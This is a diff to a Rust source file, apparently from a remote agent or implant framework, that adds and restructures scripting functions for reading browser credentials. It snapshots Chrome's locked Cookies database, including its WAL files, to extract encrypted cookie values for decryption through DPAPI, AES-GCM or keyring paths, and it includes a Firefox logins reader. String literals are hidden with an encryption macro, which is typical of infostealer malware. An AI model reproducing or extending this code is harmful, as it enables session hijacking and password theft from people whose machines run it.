@@ -1,16 +1,37 @@
 // src/agent/scripting/browser.rs
 use rhai::Engine;
+#[cfg(feature = "dep-cred-native")]
 use std::fs;
 use crate::strcrypt_rt;
 use strcrypt::aes_str;
 
+// ── dep-cred-native gate ────────────────────────────────────────────────
+// Browser vault natives (cookie/login readers). Feature ON: the real impl
+// below. Feature OFF (skeleton): DEP_MISSING stubs (dep id "credpack").
+
+/// Register the browser vault group on `engine`: the real natives when the group
+/// is active (compiled-in feature, or the credpack dep installed -
+/// fix/dep-chunk-stage), otherwise DEP_MISSING stubs.
 pub fn register(engine: &mut Engine) {
+    #[cfg(feature = "dep-cred-native")]
+    if super::depstub::group_active(super::depstub::GROUP_CRED) {
+        return register_real(engine);
+    }
+    register_stub(engine);
+}
+
+/// The real natives. Only compiled with the dep-cred-native feature
+/// .
+#[cfg(feature = "dep-cred-native")]
+pub fn register_real(engine: &mut Engine) {
 
     // ── Chrome cookies ────────────────────────────────────────────────────────
-    // Reads Chrome's SQLite Cookies database with SQLITE_OPEN_READ_ONLY so a
-    // running browser is not disturbed. The `encrypted_value` column is
-    // returned as lowercase hex; pipe it through internal_dpapi_decrypt
-    // (Windows) or the linux-keyring AES path to recover plaintext cookies.
+    // Snapshots the Cookies SQLite database (plus WAL sidecars) to a temp
+    // copy first - a running browser holds the original locked, and rows
+    // still in the WAL would be invisible to a plain read-only open. The
+    // `encrypted_value` column is returned as lowercase hex; pipe it through
+    // internal_chrome_decrypt_v10/v11 (AES-GCM master key), internal_dpapi_decrypt
+    // (legacy Windows blobs) or the linux-keyring AES path to recover plaintext.
     engine.register_fn(&aes_str!("internal_chrome_cookies"), |profile_path: &str| -> String {
         let db_path = if !profile_path.is_empty() {
             format!("{}{}", profile_path.trim_end_matches('/'), aes_str!("/Cookies"))
@@ -18,41 +39,40 @@ pub fn register(engine: &mut Engine) {
             default_chrome_cookies_path()
         };
 
-        let conn = match rusqlite::Connection::open_with_flags(
-            &db_path,
-            rusqlite::OpenFlags::SQLITE_OPEN_READ_ONLY
-                | rusqlite::OpenFlags::SQLITE_OPEN_NO_MUTEX,
-        ) {
-            Ok(c)  => c,
-            Err(e) => return format!("{}{}", aes_str!("Error: "), e),
+        let snapshot = match super::crednative::sqlite_locked_read_bytes(&db_path) {
+            Ok(b)  => b,
+            Err(e) => return e,
         };
 
-        let mut stmt = match conn.prepare(
-            &aes_str!("SELECT host_key, name, path, is_secure, expires_utc, \
-                    value, hex(encrypted_value) \
-             FROM cookies ORDER BY host_key LIMIT 5000"),
-        ) {
-            Ok(s)  => s,
-            Err(e) => return format!("{}{}", aes_str!("Error: "), e),
-        };
+        super::crednative::with_temp_db(&snapshot, |conn| {
+            let mut stmt = match conn.prepare(
+                &aes_str!("SELECT host_key, name, path, is_secure, expires_utc, \
+                        value, hex(encrypted_value) \
+                 FROM cookies ORDER BY host_key LIMIT 5000"),
+            ) {
+                Ok(s)  => s,
+                Err(e) => return Err(format!("{}{}", aes_str!("Error: "), e)),
+            };
 
-        let rows: Vec<serde_json::Value> = stmt
-            .query_map([], |row| {
-                Ok(serde_json::json!({
-                    aes_str!("host").as_str():            row.get::<_, String>(0).unwrap_or_default(),
-                    aes_str!("name").as_str():            row.get::<_, String>(1).unwrap_or_default(),
-                    aes_str!("path").as_str():            row.get::<_, String>(2).unwrap_or_default(),
-                    aes_str!("secure").as_str():          row.get::<_, bool>(3).unwrap_or(false),
-                    aes_str!("expires_utc").as_str():     row.get::<_, i64>(4).unwrap_or(0),
-                    aes_str!("value").as_str():           row.get::<_, String>(5).unwrap_or_default(),
-                    aes_str!("encrypted_value").as_str(): row.get::<_, String>(6).unwrap_or_default(),
-                }))
-            })
-            .ok()
-            .map(|r| r.filter_map(|v| v.ok()).collect())
-            .unwrap_or_default();
+            let rows: Vec<serde_json::Value> = stmt
+                .query_map([], |row| {
+                    Ok(serde_json::json!({
+                        aes_str!("host").as_str():            row.get::<_, String>(0).unwrap_or_default(),
+                        aes_str!("name").as_str():            row.get::<_, String>(1).unwrap_or_default(),
+                        aes_str!("path").as_str():            row.get::<_, String>(2).unwrap_or_default(),
+                        aes_str!("secure").as_str():          row.get::<_, bool>(3).unwrap_or(false),
+                        aes_str!("expires_utc").as_str():     row.get::<_, i64>(4).unwrap_or(0),
+                        aes_str!("value").as_str():           row.get::<_, String>(5).unwrap_or_default(),
+                        aes_str!("encrypted_value").as_str(): row.get::<_, String>(6).unwrap_or_default(),
+                    }))
+                })
+                .ok()
+                .map(|r| r.filter_map(|v| v.ok()).collect())
+                .unwrap_or_default();
 
-        serde_json::to_string(&rows).unwrap_or("[]".into())
+            Ok(serde_json::to_string(&rows).unwrap_or("[]".into()))
+        })
+        .unwrap_or_else(|e| e)
     });
 
     // ── Firefox logins ────────────────────────────────────────────────────────
@@ -73,10 +93,18 @@ pub fn register(engine: &mut Engine) {
     });
 }
 
+/// Skeleton stubs: every gated name returns DEP_MISSING:credpack.
+fn register_stub(engine: &mut Engine) {
+    let d = super::depstub::DEP_CREDPACK;
+    super::depstub::register_dep_stub(engine, d, &aes_str!("internal_chrome_cookies"));
+    super::depstub::register_dep_stub(engine, d, &aes_str!("internal_firefox_logins"));
+}
+
 // ─────────────────────────────────────────────────────────────────────────────
 // Platform-specific default path resolution
 // ─────────────────────────────────────────────────────────────────────────────
 
+#[cfg(feature = "dep-cred-native")]
 fn default_chrome_cookies_path() -> String {
     #[cfg(target_os = "windows")]
     {
@@ -94,6 +122,7 @@ fn default_chrome_cookies_path() -> String {
     String::new()
 }
 
+#[cfg(feature = "dep-cred-native")]
 fn find_firefox_logins() -> String {
     // APPDATA already points at ...\AppData\Roaming - appending the full
     // relative path again doubles it and the profile scan finds nothing.
